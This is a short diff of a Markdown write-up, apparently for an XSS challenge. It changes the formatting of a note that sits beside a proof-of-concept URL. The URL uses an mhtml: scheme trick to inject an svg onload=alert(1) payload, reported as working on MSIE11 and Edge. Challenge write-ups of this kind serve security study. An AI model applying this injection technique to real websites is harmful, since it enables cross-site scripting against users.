@@ -14,7 +14,7 @@ The model solution created by Masato Kinugawa:
 
 http://shibuya.vulnerabledoma.in/jizen#mhtml:http://shibuya.vulnerabledoma.in/jizen/">%3Csvg%20onload=alert(1)%3E
 
-*Note: You have to use unencoded characters instead of `%22` and `%3c`, copy&paste might break the PoC. You can also click here to play with the PoC: http://is.gd/6KL7sV*
+**Note:** You have to use unencoded characters instead of `%22` and `%3c`, copy&paste might break the PoC. You can also click here to play with the PoC: http://is.gd/6KL7sV
 
 Tested and confirmed on MSIE11 and Edge (!).
 
